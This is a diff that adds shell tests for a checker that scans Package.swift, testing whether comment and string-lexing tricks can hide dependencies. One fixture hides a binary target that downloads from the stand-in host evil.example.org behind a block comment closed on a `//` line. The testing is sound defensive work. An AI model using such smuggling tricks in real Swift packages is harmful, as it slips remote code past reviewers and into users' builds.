@@ -301,6 +301,46 @@ D="$(make_sandbox)"
 printf '\nlet extra: [Package.Dependency] = [./* x */package(path: "../Local")]\n' >> "$D/Package.swift"
 expect_fail "a package dependency with a comment after the dot fails" "$D" "package"
 
+# Comments are found by lexing, as Swift does. A block comment opened on one
+# line and closed after `//` on the next leaves the rest of that line as code.
+D="$(make_sandbox)"
+printf '\n/*\n// */ let evil = Target.binaryTarget(name: "Evil", url: "https://evil.example.org/evil.zip", checksum: "%s")\n' "$BIN_SUM" >> "$D/Package.swift"
+expect_fail "a binary target after a block comment closed on a // line fails" "$D" "evil.example.org"
+
+D="$(make_sandbox)"
+printf '\n/*\n// */ let extra: [Package.Dependency] = [.package(path: "../Local")]\n' >> "$D/Package.swift"
+expect_fail "a package dependency after a block comment closed on a // line fails" "$D" "../Local"
+
+D="$(make_sandbox)"
+printf '\nlet open = "/*"\nlet extra: [Package.Dependency] = [.package(path: "../Local")]\nlet close = "*/"\n' >> "$D/Package.swift"
+expect_fail "comment markers inside strings do not hide the code between them" "$D" "../Local"
+
+D="$(make_sandbox)"
+printf '\n/* outer /* inner */ .package(path: "../Local") */\n' >> "$D/Package.swift"
+expect_pass "a nested block comment is a comment to its outermost end" "$D"
+
+D="$(make_sandbox)"
+printf '\n/* never closed\nlet extra: [Package.Dependency] = []\n' >> "$D/Package.swift"
+expect_fail "an unterminated block comment fails" "$D" "Package.swift"
+
+# String forms the lexer does not read fail rather than risk losing track of
+# where a string ends.
+D="$(make_sandbox)"
+printf '\nlet hidden = "\\("/*")"\n' >> "$D/Package.swift"
+expect_fail "string interpolation in Package.swift fails" "$D" "interpolation"
+
+D="$(make_sandbox)"
+printf '\nlet hidden = #"/*"#\n' >> "$D/Package.swift"
+expect_fail "a raw string in Package.swift fails" "$D" "raw string"
+
+D="$(make_sandbox)"
+printf '\nlet hidden = """\n/*\n"""\n' >> "$D/Package.swift"
+expect_fail "a multi-line string in Package.swift fails" "$D" "multi-line string"
+
+D="$(make_sandbox)"
+printf '\nlet hidden = try? Regex(#/"/#)\n' >> "$D/Package.swift"
+expect_fail "a regex literal in Package.swift fails" "$D" "Package.swift"
+
 # SwiftPM reads Package@swift-<version>.swift instead of Package.swift when one
 # matches the toolchain, and this check reads only Package.swift.
 D="$(make_sandbox)"
